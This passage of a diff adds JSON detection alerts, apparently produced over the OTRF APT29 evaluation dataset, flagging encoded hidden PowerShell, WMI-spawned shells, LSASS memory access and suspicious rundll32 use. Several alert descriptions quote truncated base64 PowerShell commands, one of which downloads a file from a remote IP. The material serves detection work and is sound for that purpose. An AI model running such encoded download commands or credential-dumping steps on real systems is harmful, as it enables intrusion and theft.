+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148085",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#149014"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:58:06Z",
+          "alert_id": "b59af05ef28c7fa1",
+          "title": "PowerShell Started Without Profile or Policy",
+          "severity": "low",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.095928617,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148085",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#149014"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:58:06Z",
+          "alert_id": "d28144ddae2cf3b3",
+          "title": "PowerShell Download or Hidden Command Line",
+          "severity": "medium",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.141563783,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB...; parent: C:\\Windows\\System32\\control.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148085",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#149014"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:59:09Z",
+          "alert_id": "45baa2b57575108f",
+          "title": "Encoded PowerShell Command Line",
+          "severity": "medium",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.095526375,
+          "user": "DMEVALS\\UTICA$",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156347",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156212",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#424562",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#454847",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425895",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425909",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459363",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459373"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:59:09Z",
+          "alert_id": "9fb1e86091923532",
+          "title": "Program Started by the WMI Provider Host",
+          "severity": "low",
+          "techniques": [
+            "T1047"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.099641126,
+          "user": "DMEVALS\\UTICA$",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156347",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156212",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#424562",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#454847",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425895",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425909",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459363",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459373"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:59:09Z",
+          "alert_id": "ad171231d7282ff6",
+          "title": "Shell Started by the WMI Provider Host",
+          "severity": "high",
+          "techniques": [
+            "T1047"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.098497956,
+          "user": "DMEVALS\\UTICA$",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAu...; parent: C:\\Windows\\System32\\wbem\\WmiPrvSE.exe; account: DMEVALS\\dschrute",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156347",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#156212",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#424562",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#454847",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425895",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#425909",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459363",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#459373"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:59:10.911000Z",
+          "alert_id": "2f07883fb844eeb5",
+          "title": "LSASS Process Memory Access",
+          "severity": "high",
+          "techniques": [
+            "T1003.001"
+          ],
+          "tactics": [
+            "credential-access"
+          ],
+          "score": 0.107768533,
+          "user": null,
+          "description": "event 10; program: C:\\windows\\system32\\m.exe; target process: C:\\windows\\system32\\lsass.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#157170"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:59:47.268000Z",
+          "alert_id": "17a67da80b608591",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.018277061,
+          "user": null,
+          "description": "event 11; program: C:\\Program Files\\Microsoft Office\\Root\\Office16\\SDXHelper.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\Office\\SolutionPackages\\8b05ab141beabd2172531e9699ab7b7f\\PackageResources\\OfflineFiles\\office_bb798de0be696d51c249fa1360f329b6.js",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162168",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162169",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162181",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162182",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162209",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162210",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162251",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162252",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162260",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162261",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162275",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162276",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162287",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162288",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162295",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162296",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162565",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162566",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162571",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162572",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162577",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162578",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162615",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162616",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162619",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162620",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162623",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162624",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162625",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162626",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162627",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162628",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162633",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162634",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162647",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162648",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162710",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162711",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162766",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162767",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162768",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162769",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162783",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162784",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162785",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162786",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162787",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162788",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162789",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162790",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162791",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162792",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162793",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162794",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162799",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162801",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162803",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162805",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162806",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162808",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162812",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162813",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162814",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162815",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162818",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162819",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162893",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162894",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162921",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162922",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162950",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162951",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162954",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162955",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162956",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162957",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162961",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162962",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162965",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162966",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162971",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162972",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162977",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162978",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162981",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162982",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162983",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#162984",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163042",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163043",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163046",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163047",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163060",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163061",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163062",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163063",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163066",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163067",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163068",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163069",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163071",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163072",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163073",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163074",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163077",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163078",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163081",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163082",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163094",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163095",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163100",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#163101",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#164345",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#164348",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#164637",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#164638",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166182",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166184",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166186",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166189",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166194",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#166197",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167002",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167003",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167004",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167005",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167006",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167007",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167008",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167009",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167012",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167013",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167057",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167058",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167077",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167078",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167138",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167139",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167152",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167153",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167154",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167155",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167183",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167184",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167185",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167186",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167189",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167190",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167192",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#167193"
+          ]
+        },
+        {
+          "time": "2020-05-02T08:10:05Z",
+          "alert_id": "d8aef059a8f73e25",
+          "title": "Suspicious Rundll32 Execution",
+          "severity": "medium",
+          "techniques": [
+            "T1218.011"
+          ],
+          "tactics": [
+            "defense-evasion"
+          ],
+          "score": 0.061159072,
+          "user": "NT AUTHORITY\\LOCAL SERVICE",
+          "description": "event 4688; program: C:\\Windows\\System32\\rundll32.exe; command: rundll32.exe C:\\windows\\system32\\davclnt.dll,DavSetCookie d.docs.live.net@SSL https://d.docs.live.net/E260BEAE58AE0245; parent: C:\\Windows\\System32\\svchost.exe; account: DMEVALS\\dschrute",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#365081",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#365146",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#364862",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#364969"
+          ]
+        },
+        {
+          "time": "2020-05-02T08:11:46.756000Z",
+          "alert_id": "f920e698c94a528e",
+          "title": "Remote Thread Created",
+          "severity": "low",
+          "techniques": [
+            "T1055"
+          ],
+          "tactics": [
+            "defense-evasion",
+            "privilege-escalation"
+          ],
+          "score": 0.046029279,
+          "user": null,
+          "description": "event 8; program: C:\\Windows\\System32\\csrss.exe; target process: C:\\Windows\\System32\\svchost.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398137",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398139",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398141",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398142",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398145",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398147",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398151",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398154",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398156",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398161",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398163",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398165",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398166",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398169",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398171",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398173",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398175",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398177",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398179",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398181",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398183",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398185",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398187",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398189",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398199",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398201",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398203",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398205",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398207",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398209",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398211",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398213",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398214",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398217",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398219",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398221",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398223",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398225",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#398227",
